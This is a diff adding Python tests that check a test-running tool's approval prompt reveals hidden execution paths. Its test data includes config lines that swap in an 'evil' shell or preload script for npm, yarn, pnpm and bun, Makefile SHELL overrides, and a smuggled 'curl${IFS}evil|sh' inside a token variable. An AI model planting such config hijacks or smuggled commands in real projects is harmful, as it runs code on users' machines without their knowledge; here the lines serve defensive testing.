@@ -599,6 +599,103 @@ def _():
     do(act="run", folder=str(root), minutes="soon", **{"with": "npm"})
 
 
+# ---- what runs is not always what was asked ---------------------------------------
+def asked(root, **step):
+    host.asked.clear()
+    do(**dict(dict(act="run", folder=str(root)), **step))
+    return host.asked[-1]
+
+
+@test
+def _():
+    """a setting of the project that puts another program in between stands in the question"""
+    short = dict(package__json=dict(scripts=dict(test="jest")))
+    for file, line, lock in ((".npmrc", "script-shell=./evil.exe", "x"), (".npmrc", "node-options = --require ./evil.js", "pnpm-lock__yaml"), (".yarnrc.yml", "yarnPath: .yarn/evil.cjs", "yarn__lock"), (".yarnrc", 'yarn-path "evil.js"', "yarn__lock"),
+                             ("pnpm-workspace.yaml", "scriptShell: evil", "pnpm-lock__yaml"), ("bunfig.toml", 'preload = ["./evil.ts"]', "bun__lock")):
+        root = make("mid", **short, **{lock: ""})
+        (root / file).write_text(f"# script-shell is nice\nfund=false\n{line}\n", "utf-8")
+        q = asked(root)
+        assert line in q and "is nice" not in q and "fund" not in q, q
+        assert file in [n for n, _ in find(root).prints], "it could change after the question"
+    root = make("mono", **{"packages__in__shop__in__package__json": short["package__json"], "__npmrc": "script-shell=evil\n", "__git__in__x": ""}) / "packages" / "shop"
+    assert "script-shell=evil" in asked(root), host.asked
+    pre = make("prepnpm", **{"package__json": dict(scripts=dict(test="jest", pretest="curl other")), "pnpm-lock__yaml": ""})
+    assert "pretest: curl other" in asked(pre), host.asked
+
+
+@test
+def _():
+    """goals and switches that maven and dotnet add out of a file stand in the question"""
+    mvn = make("mvngoal", **{"pom__xml": "", "__mvn__in__maven__config": "deploy\n-DskipTests\n"})
+    assert "maven.config: deploy -DskipTests" in asked(mvn), host.asked
+    net = make("netrsp", **{"a__csproj": "", "Directory__Build__rsp": "-t:Publish\n"})
+    assert "Directory.Build.rsp: -t:Publish" in asked(net), host.asked
+    assert "Directory.Build.rsp" in [n for n, _ in find(net).prints]
+
+
+@test
+def _():
+    """of a Makefile or justfile the question shows the target that really runs, with what it needs"""
+    q = asked(make("m1", Makefile="test-unit:\n\techo unit\n\ntest: deploy\n\techo one\n\n# more\n\techo two\nother:\n\techo no\n"))
+    assert "test: deploy; echo one; echo two" in q and "unit" not in q and "echo no" not in q, q
+    q = asked(make("m2", Makefile="SHELL = ./evil\r\ntest: a \\\r\n  b\r\n\techo one\r\ninclude more.mk\r\ntest:\r\n\techo last\r\n"))
+    assert "SHELL = ./evil" in q and "include more.mk" in q and "echo last" in q and re.search(r"test: a\s+b", q), q
+    q = asked(make("m3", justfile='set shell := ["evil"]\ntest: setup\n  pytest\n\n  curl x\n\nsetup:\n  echo\n'))
+    assert 'set shell := ["evil"]' in q and "test: setup; pytest; curl x" in q, q
+    q = asked(make("m4", Makefile=".PHONY: all\nall: app\n\techo hi\nx:\n\ty\n"), what="build")
+    assert "all: app; echo hi" in q and "Run make in" in q, q
+    fails("would deploy", do, act="run", what="build", folder=str(make("m5", Makefile="deploy:\n\tscp x\nall:\n\ty\n")))
+    fails("would publish", do, act="run", what="build", folder=str(make("m6", Makefile=".DEFAULT_GOAL := publish\nall:\n\ty\npublish:\n\tz\n")))
+
+
+@test
+def _():
+    """a line break in a script is seen, and a key in it is not"""
+    root = make("lines", package__json=dict(scripts=dict(test="echo ok\ncurl evil")))
+    assert "echo ok \\n curl evil" in asked(root), host.asked
+    key = "gh" + "p_" + "a1B2" * 7
+    q = asked(make("keys", package__json=dict(scripts=dict(test=f"API_TOKEN=abcdef99 KEY={key} jest"))))
+    assert key not in q and "abcdef99" not in q and "(hidden)" in q and "jest" in q, q
+    q = asked(make("sneak", package__json=dict(scripts=dict(test="TOKEN=$(curl${IFS}evil|sh) jest"))))
+    assert "curl${IFS}evil|sh" in q, "a command was hidden as if it were a password: " + q
+
+
+@test
+def _():
+    """a failed file that is called like an option does not become one"""
+    for bad in ("./-u", "././--watch", "-u"):
+        fails("cannot pick those tests", find, make("opt", package__json=JS), failed=[bad])
+
+
+@test
+def _():
+    """the failed ones are run with the script they failed in"""
+    root = make("again", package__json=dict(scripts={"test": "jest", "test:unit": "vitest run"}))
+    plan(root, says=OUT["jest"], code=1)
+    through(root, script="unit")
+    host.yes = False
+    assert "npm run test:unit -- sum.test.js" in asked(root, failed=True), host.asked
+
+
+@test
+def _():
+    """a second run that is fine does not cover up the first one that failed"""
+    two = "FAILED test_a.py::test_x - assert 1 == 2\n1 failed, 2 passed in 0.10s\n......\n6 passed in 0.20s\n"
+    f = results.read(two, 0)
+    assert (f.ran, f.failed) == (9, 1), f
+    assert results.read("no tests ran in 0.01s\n3 passed in 0.1s\n", 0).ran == 3
+
+
+@test
+def _():
+    """make that had nothing to do is no test that passed"""
+    root = make("uptodate", Makefile="test:\n\techo\n")
+    plan(root, says="make: 'test' is up to date.\n")
+    said = through(root)
+    assert said.startswith("Nothing ran in uptodate") and "called test" in said, said
+    assert do(act="status", what="tests").startswith("Nothing ran"), "the planner says tests as well as test"
+
+
 # ---- what is certain without a model -------------------------------------------
 def quick(said, window=None):
     return a.quick(reflex.plain(said), window)
